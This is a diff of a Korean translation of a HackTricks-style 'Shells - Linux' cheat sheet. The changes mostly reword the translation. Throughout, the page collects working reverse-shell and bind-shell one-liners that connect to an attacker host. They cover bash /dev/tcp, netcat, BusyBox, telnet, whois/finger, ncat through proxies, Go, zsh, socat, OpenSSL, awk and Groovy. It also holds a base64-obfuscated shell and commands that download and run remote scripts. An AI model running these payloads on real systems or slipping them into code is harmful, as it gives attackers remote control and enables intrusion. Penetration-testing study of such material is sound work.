@@ -1,14 +1,14 @@
-# Shells - Linux
+# <span class="translation-source-anchor" id="shells---linux"></span>셸 - Linux
 
 {{#include ../../banners/hacktricks-training.md}}
 
-**이러한 shells에 궁금한 점이 있으면** [**https://explainshell.com/**](https://explainshell.com/)**에서 확인할 수 있습니다.**<sup>[[9]](#references)</sup>
+이 셸에 대해 궁금한 점이 있으면 [explainshell](https://explainshell.com/)에서 확인할 수 있습니다.<sup>[[9]](#references)</sup>
 
-## Full TTY
+## <span class="translation-source-anchor" id="full-tty"></span>완전한 TTY
 
-**reverse shell을 얻은 후에는**[ **이 페이지를 읽고 full TTY를 얻으세요**](full-ttys.md)**.**
+**리버스 셸을 얻었다면**[ **이 페이지를 읽고 완전한 TTY를 확보하세요**](full-ttys.md).
 
-아래에 모아 둔 기본 reverse-shell payload는 HighOn.Coffee 및 PayloadsAllTheThings 치트 시트에도 문서화되어 있습니다. payload를 선택하기 전에 대상에서 해당 인터프리터와 유틸리티를 사용할 수 있는지 확인하세요.<sup>[[1]](#references)[[4]](#references)</sup>
+아래에 모아 둔 기본 리버스 셸 페이로드는 HighOn.Coffee와 PayloadsAllTheThings의 치트 시트에도 문서화되어 있습니다. 페이로드를 선택하기 전에 대상에서 인터프리터와 유틸리티를 사용할 수 있는지 확인하세요.<sup>[[1]](#references)[[4]](#references)</sup>
 
 ## Bash | sh
 
@@ -25,9 +25,9 @@ exec 5<>/dev/tcp/<ATTACKER-IP>/<PORT>; while read line 0<&5; do $line 2>&5 >&5; 
 exec >&0
 ```
 
-다른 shell도 확인하는 것을 잊지 마세요: sh, ash, bsh, csh, ksh, zsh, pdksh, tcsh, bash.
+다른 셸도 확인하는 것을 잊지 마세요: sh, ash, bsh, csh, ksh, zsh, pdksh, tcsh, bash.
 
-### 기호에 안전한 shell
+### <span class="translation-source-anchor" id="symbol-safe-shell"></span>기호에 안전한 셸
 
 ```bash
 #If you need a more stable connection do:
@@ -38,30 +38,30 @@ bash -c 'bash -i >& /dev/tcp/<ATTACKER-IP>/<PORT> 0>&1'
 echo bm9odXAgYmFzaCAtYyAnYmFzaCAtaSA+JiAvZGV2L3RjcC8xMC44LjQuMTg1LzQ0NDQgMD4mMScK | base64 -d | bash 2>/dev/null
 ```
 
-#### Shell 설명
+#### <span class="translation-source-anchor" id="shell-explanation"></span>셸 설명
 
-다음 항목은 Bash의 문서화된 interactive 및 redirection 동작을 요약합니다:<sup>[[10]](#references)[[11]](#references)</sup>
+다음은 Bash에 문서화된 대화형 동작 및 리디렉션 동작을 요약한 내용입니다.<sup>[[10]](#references)[[11]](#references)</sup>
 
-1. **`bash -i`**: 명령의 이 부분은 interactive (`-i`) Bash shell을 시작합니다.
-2. **`>&`**: 명령의 이 부분은 **standard output** (`stdout`)과 **standard error** (`stderr`)를 **같은 대상으로 redirect**하는 축약 표기입니다.
-3. **`/dev/tcp/<ATTACKER-IP>/<PORT>`**: 지정된 IP 주소와 port로의 **TCP connection을 나타내는** 특수 파일입니다.
-   - **출력 및 오류 stream을 이 파일로 redirect**하면 명령은 interactive shell 세션의 출력을 공격자의 시스템으로 전송합니다.
-4. **`0>&1`**: 명령의 이 부분은 **standard input (`stdin`)을 standard output (`stdout`)과 같은 대상으로 redirect**합니다.
+1. **`bash -i`**: 명령의 이 부분은 대화형(`-i`) Bash 셸을 시작합니다.
+2. **`>&`**: 명령의 이 부분은 **표준 출력** (`stdout`)과 **표준 오류** (`stderr`)를 **같은 대상으로** 리디렉션하는 축약 표기입니다.
+3. **`/dev/tcp/<ATTACKER-IP>/<PORT>`**: 지정된 IP 주소 및 포트에 대한 **TCP 연결을 나타내는** 특수 파일입니다.
+   - **출력 및 오류 스트림을 이 파일로 리디렉션**하면, 대화형 셸 세션의 출력이 공격자의 컴퓨터로 전송됩니다.
+4. **`0>&1`**: 명령의 이 부분은 **표준 입력(`stdin`)을 표준 출력(`stdout`)과 같은 대상으로 리디렉션합니다**.
 
-### 파일에 작성한 후 실행
+### <span class="translation-source-anchor" id="create-in-file-and-execute"></span>파일을 만들고 실행
 
 ```bash
 echo -e '#!/bin/bash\nbash -i >& /dev/tcp/1<ATTACKER-IP>/<PORT> 0>&1' > /tmp/sh.sh; bash /tmp/sh.sh;
 wget http://<IP attacker>/shell.sh -P /tmp; chmod +x /tmp/shell.sh; /tmp/shell.sh
 ```
 
-## Forward Shell
+## <span class="translation-source-anchor" id="forward-shell"></span>포워드 셸
 
-RCE는 가능하지만 reverse shell이 firewall, NAT 또는 outbound filtering으로 차단된 경우, RCE 채널을 통한 forward shell로 반대화형 세션을 제공할 수 있습니다.<sup>[[12]](#references)</sup>
+RCE를 사용할 수 있지만 방화벽, NAT 또는 아웃바운드 필터링으로 리버스 셸이 차단된 경우, RCE 채널을 통한 포워드 셸로 반대화형 세션을 제공할 수 있습니다.<sup>[[12]](#references)</sup>
 
-이 용도의 권장 도구는 [toboggan](https://github.com/n3rada/toboggan.git)입니다. 이 도구는 command-execution primitive를 대화형 세션으로 래핑합니다.<sup>[[12]](#references)</sup>
+이 용도에 권장되는 도구는 [toboggan](https://github.com/n3rada/toboggan.git)입니다. 이 도구는 명령 실행 프리미티브를 대화형 세션으로 감싸 줍니다.<sup>[[12]](#references)</sup>
 
-toboggan을 사용하려면 대상 시스템의 RCE 환경에 맞는 Python 모듈을 작성하세요. 모듈 인터페이스는 command output을 반환하는 `execute(command, timeout)` 함수를 요구합니다.<sup>[[12]](#references)</sup> 예를 들어 `nix.py`라는 모듈은 다음과 같이 구성할 수 있습니다:
+toboggan을 사용하려면 대상 시스템의 RCE 환경에 맞게 Python 모듈을 작성하세요. 모듈 인터페이스는 명령 출력을 반환하는 `execute(command, timeout)` 함수를 요구합니다.<sup>[[12]](#references)</sup> 예를 들어 `nix.py`라는 모듈은 다음과 같은 구조로 작성할 수 있습니다:
 
 ```python3
 import jwt
@@ -87,23 +87,23 @@ def execute(command: str, timeout: float = None) -> str:
     return response.text
 ```
 
-toboggan의 현재 명령줄 형식으로 모듈을 실행합니다:<sup>[[12]](#references)</sup>
+현재 toboggan 명령줄 형식으로 모듈을 실행하세요.<sup>[[12]](#references)</sup>
 
 ```shell
 toboggan nix.py
 ```
 
-이렇게 하면 interactive session이 시작됩니다. 내장 Burp Suite backend를 사용하려면 `toboggan --request burp_request.xml`을 사용하고, command-wrapper backend를 사용하려면 `toboggan --exec-wrapper '<command_template>'`을 사용하세요.<sup>[[12]](#references)</sup>
+그러면 대화형 세션이 시작됩니다. 기본 제공되는 Burp Suite 백엔드를 사용하려면 `toboggan --request burp_request.xml`을 사용하고, 명령 래퍼 백엔드에는 `toboggan --exec-wrapper '<command_template>'`을 사용하세요.<sup>[[12]](#references)</sup>
 
-또 다른 방법으로 `IppSec` forward-shell 구현을 사용할 수 있습니다 [**https://github.com/IppSec/forward-shell**](https://github.com/IppSec/forward-shell).<sup>[[13]](#references)</sup>
+또 다른 방법으로 `IppSec`의 포워드 셸 구현 [**https://github.com/IppSec/forward-shell**](https://github.com/IppSec/forward-shell)을 사용할 수 있습니다.<sup>[[13]](#references)</sup>
 
 다음 부분을 수정해야 합니다:<sup>[[13]](#references)</sup>
 
 - 취약한 호스트의 URL
-- payload의 prefix와 suffix(있는 경우)
-- payload를 전송하는 방법(headers? data? 추가 정보?)
+- 페이로드의 접두사와 접미사(있는 경우)
+- 페이로드를 전송하는 방식(헤더? 데이터? 추가 정보?)
 
-그런 다음 **명령을 전송**하거나 **`upgrade` 명령을 사용**해 완전한 PTY를 얻을 수 있습니다. 이 구현은 약 1.3초 간격으로 출력을 폴링합니다.<sup>[[13]](#references)</sup>
+그런 다음 **명령을 전송**하거나 **`upgrade` 명령**을 사용해 완전한 PTY를 얻을 수 있습니다. 구현은 약 1.3초 간격으로 출력을 폴링합니다.<sup>[[13]](#references)</sup>
 
 ## Netcat
 
@@ -117,7 +117,7 @@ rm -f /tmp/bkpipe;mknod /tmp/bkpipe p;/bin/sh 0</tmp/bkpipe | nc <ATTACKER-IP> <
 
 ## BusyBox
 
-BusyBox는 여러 유틸리티를 하나의 작은 실행 파일로 통합하며, 소형 또는 임베디드 Linux 시스템에서 흔히 사용됩니다. 독립 실행형 `nc`가 없다면 BusyBox에서 이를 제공하는지 확인하세요:<sup>[[8]](#references)[[19]](#references)</sup>
+BusyBox는 여러 유틸리티를 하나의 작은 실행 파일로 결합하며, 소형 또는 임베디드 Linux 시스템에서 흔히 사용됩니다. 독립 실행형 `nc`가 없다면 BusyBox에서 해당 명령을 제공하는지 확인하세요:<sup>[[8]](#references)[[19]](#references)</sup>
 
 ```bash
 busybox --list-full | grep -E '(^|/)nc$'
@@ -133,13 +133,13 @@ rm -f /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|busybox nc <ATTACKER-IP> <
 
 ## gsocket
 
-[공식 배포 안내](https://www.gsocket.io/deploy/)를 확인하세요.<sup>[[14]](#references)</sup>
+공식 배포 안내는 [https://www.gsocket.io/deploy/](https://www.gsocket.io/deploy/)에서 확인하세요.<sup>[[14]](#references)</sup>
 
 ```bash
 bash -c "$(curl -fsSL gsocket.io/x)"
 ```
 
-## Telnet
+## <span class="translation-source-anchor" id="telnet"></span>텔넷
 
 ```bash
 telnet <ATTACKER-IP> <PORT> | /bin/sh #Blind
@@ -156,7 +156,7 @@ rm -f /tmp/bkpipe;mknod /tmp/bkpipe p;/bin/sh 0</tmp/bkpipe | telnet <ATTACKER-I
 while true; do nc -l <port>; done
 ```
 
-Whois 섹션에서 설명한 것과 동일한 Enter/CTRL+D 입력 시퀀스를 사용합니다.<sup>[[3]](#references)</sup>
+Whois 섹션에서 설명한 것과 동일한 Enter/CTRL+D 입력 순서를 사용하세요.<sup>[[3]](#references)</sup>
 
 **피해자**
 
@@ -164,7 +164,7 @@ Whois 섹션에서 설명한 것과 동일한 Enter/CTRL+D 입력 시퀀스를 �
 export X=Connected; while true; do X=`eval $(whois -h <IP> -p <Port> "Output: $X")`; sleep 1; done
 ```
 
-## Python
+## <span class="translation-source-anchor" id="python"></span>파이썬
 
 ```bash
 #Linux
@@ -217,9 +217,9 @@ victim> ncat <ip> <port,eg.443> --ssl  -c  "bash -i 2>&1"
 attacker> ncat -l <port,eg.443> --ssl
 ```
 
-### 명시적 아웃바운드 프록시 사용
+### <span class="translation-source-anchor" id="through-an-explicit-outbound-proxy"></span>명시적인 아웃바운드 프록시를 통해
 
-대상이 HTTP `CONNECT` 또는 SOCKS 프록시에 연결할 수 있지만 listener에 직접 TCP 연결을 열 수 없다면, **Ncat**을 connect 모드로 사용하세요. 프록시가 listener의 호스트와 포트로의 터널링을 허용해야 합니다. `CONNECT`는 연결 설정 후에만 바이트를 전달하므로, 일반 셸은 HTTP 트래픽이 아니며 HTTP 프록시를 사용한다고 해서 암호화되는 것도 아닙니다.<sup>[[20]](#references)[[21]](#references)[[22]](#references)</sup>
+대상에서 HTTP `CONNECT` 또는 SOCKS 프록시에 연결할 수 있지만 리스너에 직접 TCP 연결을 열 수 없다면, 연결 모드에서 **Ncat**을 사용하세요. 프록시는 리스너의 호스트와 포트로 터널을 허용해야 합니다. `CONNECT`는 연결이 설정된 후에만 바이트를 전달하므로, 일반 셸은 **HTTP 트래픽이 아니며** HTTP 프록시를 사용한다는 이유만으로 암호화되지도 않습니다.<sup>[[20]](#references)[[21]](#references)[[22]](#references)</sup>
 
 ```bash
 # Attacker: expose a listener reachable from the proxy
@@ -232,9 +232,9 @@ ncat --proxy <PROXY_HOST>:<PROXY_PORT> --proxy-type http --exec "/bin/sh -i" <AT
 ncat --proxy <PROXY_HOST>:<PROXY_PORT> --proxy-type socks5 --exec "/bin/sh -i" <ATTACKER_HOST> 443
 ```
 
-인증이 필요한 proxy의 경우, Ncat은 `--proxy-auth` 또는 `NCAT_PROXY_AUTH`를 지원합니다(후자는 명령 인수에 자격 증명을 넣지 않아도 됩니다).<sup>[[23]](#references)</sup> 기본적으로 목적지 호스트 이름은 proxy에서 확인합니다. 로컬에서 확인해야 하는 경우에만 `--proxy-dns local`을 사용하세요.<sup>[[23]](#references)</sup> proxy가 `CONNECT` 이외의 TLS 또는 애플리케이션 프로토콜을 강제하는 경우, 포트 443이 raw shell을 위장한다고 가정하지 말고 적절한 암호화 전송을 사용하세요. WebSocket 기반 전송은 [tunneling and port forwarding](../tunneling-and-port-forwarding.md)을 참고하세요.<sup>[[22]](#references)[[24]](#references)</sup>
+인증 프록시의 경우 Ncat은 `--proxy-auth` 또는 `NCAT_PROXY_AUTH`를 지원합니다(후자는 명령 인수에 자격 증명을 넣지 않아도 됩니다).<sup>[[23]](#references)</sup> 기본적으로 대상 호스트 이름은 프록시가 확인합니다. 로컬에서 이름을 확인해야 하는 경우에만 `--proxy-dns local`을 사용하세요.<sup>[[23]](#references)</sup> 프록시가 `CONNECT` 이외의 TLS 또는 애플리케이션 프로토콜을 강제한다면, 포트 443이 일반 셸을 위장해 줄 것이라고 가정하지 말고 적절한 암호화 전송을 사용하세요. WebSocket 기반 전송은 [터널링 및 포트 포워딩](../tunneling-and-port-forwarding.md)을 참조하세요.<sup>[[22]](#references)[[24]](#references)</sup>
 
-## Golang
+## <span class="translation-source-anchor" id="golang"></span>Go 언어
 
 ```bash
 echo 'package main;import"os/exec";import"net";func main(){c,_:=net.Dial("tcp","192.168.0.134:8080");cmd:=exec.Command("/bin/sh");cmd.Stdin=c;cmd.Stdout=c;cmd.Stderr=c;cmd.Run()}' > /tmp/t.go && go run /tmp/t.go && rm /tmp/t.go
@@ -294,7 +294,7 @@ or
 https://gitlab.com/0x4ndr3/blog/blob/master/JSgen/JSgen.py
 ```
 
-## Zsh (내장 TCP)
+## <span class="translation-source-anchor" id="zsh-built-in-tcp"></span>Zsh(내장 TCP)
 
 ```bash
 # Requires no external binaries; leverages zsh/net/tcp module
@@ -303,7 +303,7 @@ zsh -c 'zmodload zsh/net/tcp; ztcp <ATTACKER-IP> <PORT>; zsh -i <&$REPLY >&$REPL
 
 ## Rustcat (rcat)
 
-[https://github.com/robiot/rustcat](https://github.com/robiot/rustcat) – Rust로 작성된 최신 netcat 유사 리스너.<sup>[[5]](#references)</sup>
+[https://github.com/robiot/rustcat](https://github.com/robiot/rustcat) – Rust로 작성된 최신 netcat 유사 리스너입니다.<sup>[[5]](#references)</sup>
 
 ```bash
 # Attacker – interactive listener with history & tab-completion
@@ -315,13 +315,13 @@ curl -L https://github.com/robiot/rustcat/releases/download/v3.0.0/rcat-v3.0.0-l
   && /tmp/rcat connect -s /bin/bash <ATTACKER-IP> 55600
 ```
 
-프로젝트에 문서화된 기능은 다음과 같습니다:<sup>[[5]](#references)</sup>
-- 대화형 모드에서 명령어 기록과 탭 자동 완성
-- `connect`에서 사용할 셸 실행 파일을 선택하는 `-s`
+프로젝트 문서에 명시된 기능은 다음과 같습니다.<sup>[[5]](#references)</sup>
+- 대화형 모드에서 명령 기록 및 탭 자동 완성
+- `-s`: `connect`에서 사용할 셸 실행 파일을 선택합니다.
 
 ## pwncat-cs
 
-이미 **raw reverse shell**이 있지만 더 유용한 세션을 설정할 수 있는 리스너가 필요하다면, `pwncat-cs`가 연결을 처리하고 원격 PTY를 시도할 수 있습니다.<sup>[[7]](#references)</sup>
+이미 **어떤 종류든 일반 리버스 셸**이 있지만 더 사용하기 편한 세션을 설정할 수 있는 리스너가 필요하다면, `pwncat-cs`가 연결을 처리하고 원격 PTY를 설정하려고 시도합니다.<sup>[[7]](#references)</sup>
 
 ```bash
 # Attacker - catch a plain reverse shell and auto-upgrade it when possible
@@ -332,11 +332,11 @@ pwncat-cs -lp 4444
 bash -c 'bash -i >& /dev/tcp/<ATTACKER-IP>/4444 0>&1'
 ```
 
-또한 **암호화된** `ssl-bind` 및 `ssl-connect` 채널도 지원하므로, 전송 암호화가 필요할 때 `ncat --ssl` 또는 `socat OPENSSL:` payload와 함께 사용할 수 있습니다.<sup>[[7]](#references)</sup>
+또한 **암호화된** `ssl-bind` 및 `ssl-connect` 채널을 지원하므로, 전송 암호화가 필요한 경우 `ncat --ssl` 또는 `socat OPENSSL:` 페이로드와 함께 사용할 수 있습니다.<sup>[[7]](#references)</sup>
 
-## revsh (암호화 및 피벗 준비 완료)
+## <span class="translation-source-anchor" id="revsh-encrypted--pivot-ready"></span>revsh(암호화 및 피벗 지원)
 
-`revsh`는 **암호화된 Diffie-Hellman 터널**을 통해 full TTY를 제공하며, reverse VPN과 유사한 피벗을 위해 선택적으로 **TUN/TAP** 인터페이스를 연결할 수 있는 작은 C 클라이언트/서버입니다.<sup>[[6]](#references)</sup>
+`revsh`는 **암호화된 Diffie-Hellman 터널**을 통해 완전한 TTY를 제공하는 소형 C 클라이언트/서버이며, 역방향 VPN과 유사한 피벗을 위해 **TUN/TAP** 인터페이스를 선택적으로 연결할 수 있습니다.<sup>[[6]](#references)</sup>
 
 ```bash
 # Build after preparing the OpenSSL dependency as described in the repository README
@@ -349,18 +349,18 @@ revsh -c 0.0.0.0:443
 ./revsh <ATTACKER-IP>:443
 ```
 
-`revsh`에 문서화된 유용한 플래그는 다음과 같습니다:<sup>[[6]](#references)</sup>
-- `-b`: bind-shell 모드 (양쪽에서 활성화)
+`revsh` 문서에 명시된 유용한 플래그는 다음과 같습니다.<sup>[[6]](#references)</sup>
+- `-b`: 바인드 셸 모드(양쪽 모두에서 활성화)
 - `-D [LHOST:]LPORT` 또는 `-B [RHOST:]RPORT`: 동적 SOCKS 4/4a/5 포워딩
-- `-x`: 기본 TUN/TAP 설정을 포함해 프록시 자동 설정 비활성화
+- `-x`: 기본 TUN/TAP 설정을 포함해 프록시 자동 설정을 비활성화합니다.
 
-암호화된 터널은 shell 트래픽이 평문으로 노출되는 것을 방지하지만, 그 자체로 네트워크 정책을 우회하지는 않습니다.<sup>[[6]](#references)</sup>
+암호화 터널은 셸 트래픽이 평문으로 노출되는 것을 막지만, 그 자체로 네트워크 정책을 우회하지는 않습니다.<sup>[[6]](#references)</sup>
 
 ## OpenSSL
 
-이 섹션에서는 OpenSSL의 `req`, `s_server`, `s_client` 명령을 사용해 인증서를 만들고 TLS를 통해 shell을 전달합니다.<sup>[[15]](#references)[[16]](#references)[[17]](#references)</sup>
+이 섹션에서는 OpenSSL의 `req`, `s_server`, `s_client` 명령을 사용해 인증서를 만들고 TLS를 통해 셸을 연결합니다.<sup>[[15]](#references)[[16]](#references)[[17]](#references)</sup>
 
-공격자 (Kali)
+공격자(Kali)
 
 ```bash
 openssl req -x509 -newkey rsa:4096 -keyout key.pem -out cert.pem -days 365 -nodes #Generate certificate
@@ -377,7 +377,7 @@ mkfifo /tmp/.s; /bin/sh -i </tmp/.s 2>&1 | openssl s_client -quiet -connect <ATT
 mkfifo /tmp/.s; /bin/sh -i </tmp/.s 2>&1 | openssl s_client -quiet -servername <DOMAIN> -verify_return_error -verify_hostname <DOMAIN> -connect <ATTACKER_IP>:<PORT> >/tmp/.s; rm /tmp/.s
 ```
 
-분리된 입력/출력 채널을 원한다면 여전히 기존의 **two-listener** 패턴을 사용할 수 있습니다.<sup>[[16]](#references)[[17]](#references)</sup>
+입력/출력 채널을 분리하려면 기존의 **리스너 2개** 패턴을 계속 사용할 수 있습니다.<sup>[[16]](#references)[[17]](#references)</sup>
 
 ```bash
 #Linux
@@ -391,14 +391,14 @@ openssl.exe s_client -quiet -connect <ATTACKER_IP>:<PORT1>|cmd.exe|openssl s_cli
 
 [https://github.com/andrew-d/static-binaries](https://github.com/andrew-d/static-binaries)
 
-### Bind shell
+### <span class="translation-source-anchor" id="bind-shell"></span>바인드 셸
 
 ```bash
 victim> socat TCP-LISTEN:1337,reuseaddr,fork EXEC:bash,pty,stderr,setsid,sigint,sane
 attacker> socat FILE:`tty`,raw,echo=0 TCP:<victim_ip>:1337
 ```
 
-### Reverse shell
+### <span class="translation-source-anchor" id="reverse-shell"></span>리버스 셸
 
 ```bash
 attacker> socat TCP-LISTEN:1337,reuseaddr FILE:`tty`,raw,echo=0
@@ -411,7 +411,7 @@ victim> socat TCP4:<attackers_ip>:1337 EXEC:bash,pty,stderr,setsid,sigint,sane
 awk 'BEGIN {s = "/inet/tcp/0/<IP>/<PORT>"; while(42) { do{ printf "shell>" |& s; s |& getline c; if(c){ while ((c |& getline) > 0) print $0 |& s; close(c); } } while(c != "exit") close(s); }}' /dev/null
 ```
 
-## Finger
+## <span class="translation-source-anchor" id="finger"></span>핑거
 
 **공격자**
 
@@ -419,7 +419,7 @@ awk 'BEGIN {s = "/inet/tcp/0/<IP>/<PORT>"; while(42) { do{ printf "shell>" |& s;
 while true; do nc -l 79; done
 ```
 
-명령을 전송하려면 명령을 입력한 다음 Enter 키를 누르고 CTRL+D를 눌러 STDIN을 종료합니다.<sup>[[3]](#references)</sup>
+명령을 보내려면 명령을 입력하고 Enter 키를 누른 다음 CTRL+D를 눌러 STDIN 입력을 종료합니다.<sup>[[3]](#references)</sup>
 
 **피해자**
 
@@ -456,13 +456,13 @@ BEGIN {
 
 ## Xterm
 
-시스템의 6001번 포트에 연결을 시도합니다.<sup>[[2]](#references)</sup>
+이 명령은 포트 6001에서 시스템에 연결을 시도합니다.<sup>[[2]](#references)</sup>
 
 ```bash
 xterm -display 10.0.0.1:1
 ```
 
-reverse shell을 잡으려면 아래와 같이 6001 포트에서 수신 대기하는 X server를 사용하세요.<sup>[[2]](#references)</sup>
+리버스 셸을 수신하려면 아래와 같이 포트 6001에서 수신 대기하는 X 서버를 사용합니다.<sup>[[2]](#references)</sup>
 
 ```bash
 # Authorize host
@@ -473,7 +473,7 @@ Xnest :1
 
 ## Groovy
 
-작성: [frohoff](https://gist.github.com/frohoff/fed1ffaab9b9beeb1c76). 참고: Java reverse shell도 Groovy에서 작동합니다.<sup>[[18]](#references)</sup>
+[frohoff](https://gist.github.com/frohoff/fed1ffaab9b9beeb1c76) 작성. 참고: Java 리버스 셸은 Groovy에서도 작동합니다.<sup>[[18]](#references)</sup>
 
 ```bash
 String host="localhost";
@@ -484,29 +484,29 @@ Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new
 
 ## <span class="translation-source-anchor" id="references"></span>참고 자료
 
-- [1] [Reverse Shell 치트 시트: PHP, ASP, Netcat, Bash 및 Python](https://highon.coffee/blog/reverse-shell-cheat-sheet/)
-- [2] [Reverse Shell 치트 시트](https://pentestmonkey.net/cheat-sheet/shells/reverse-shell-cheat-sheet)
-- [3] [Reverse Shell에 Whois와 Finger 사용하기](https://tcm1911.github.io/posts/whois-and-finger-reverse-shell/)
-- [4] [PayloadsAllTheThings - Reverse Shell 치트시트](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)
-- [5] [rustcat - 최신 포트 리스너 및 Reverse Shell](https://github.com/robiot/rustcat)
-- [6] [revsh - 터미널 지원, 데이터 터널링, 고급 피벗 기능을 갖춘 Reverse Shell](https://github.com/emptymonkey/revsh)
-- [7] [pwncat (pwncat-cs) - post-exploitation 플랫폼](https://github.com/calebstewart/pwncat)
+- [1] [리버스 셸 치트 시트: PHP, ASP, Netcat, Bash 및 Python](https://highon.coffee/blog/reverse-shell-cheat-sheet/)
+- [2] [리버스 셸 치트 시트](https://pentestmonkey.net/cheat-sheet/shells/reverse-shell-cheat-sheet)
+- [3] [Whois와 Finger를 사용한 리버스 셸](https://tcm1911.github.io/posts/whois-and-finger-reverse-shell/)
+- [4] [PayloadsAllTheThings - 리버스 셸 치트 시트](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)
+- [5] [rustcat - 최신 포트 리스너 및 리버스 셸](https://github.com/robiot/rustcat)
+- [6] [revsh - 터미널 지원, 데이터 터널링, 고급 피벗 기능을 갖춘 리버스 셸](https://github.com/emptymonkey/revsh)
+- [7] [pwncat (pwncat-cs) - 포스트 익스플로잇 플랫폼](https://github.com/calebstewart/pwncat)
 - [8] [busybox | GTFOBins](https://gtfobins.org/gtfobins/busybox/)
 - [9] [explainshell.com](https://explainshell.com/)
 - [10] [Bash 참조 매뉴얼: 리디렉션](https://www.gnu.org/s/bash/manual/html_node/Redirections.html)
-- [11] [Bash 참조 매뉴얼: Bash 호출](https://www.gnu.org/software/bash/manual/html_node/Invoking-Bash.html)
+- [11] [Bash 참조 매뉴얼: Bash 실행](https://www.gnu.org/software/bash/manual/html_node/Invoking-Bash.html)
 - [12] [toboggan](https://github.com/n3rada/toboggan)
 - [13] [forward-shell](https://github.com/IppSec/forward-shell)
 - [14] [Global Socket 배포 안내](https://www.gsocket.io/deploy/)
 - [15] [openssl-req](https://docs.openssl.org/4.0/man1/openssl-req/)
 - [16] [openssl-s_server](https://docs.openssl.org/master/man1/openssl-s_server/)
 - [17] [openssl-s_client](https://docs.openssl.org/master/man1/openssl-s_client/)
-- [18] [순수 Groovy/Java Reverse Shell](https://gist.github.com/frohoff/fed1ffaab9b9beeb1c76)
+- [18] [순수 Groovy/Java 리버스 셸](https://gist.github.com/frohoff/fed1ffaab9b9beeb1c76)
 - [19] [BusyBox](https://busybox.net/about.html)
-- [20] [Ncat 프록시 사용](https://nmap.org/ncat/guide/ncat-proxy.html)
+- [20] [Ncat 프록시 설정](https://nmap.org/ncat/guide/ncat-proxy.html)
 - [21] [Ncat 명령 실행](https://nmap.org/ncat/guide/ncat-exec.html)
 - [22] [RFC 9110: CONNECT](https://www.rfc-editor.org/rfc/rfc9110.html#section-9.3.6)
-- [23] [Ncat 참조 안내서](https://nmap.org/book/ncat-man.html)
+- [23] [Ncat 참조 가이드](https://nmap.org/book/ncat-man.html)
 - [24] [wstunnel README](https://github.com/erebe/wstunnel/blob/main/README.md)
 
 {{#include ../../banners/hacktricks-training.md}}
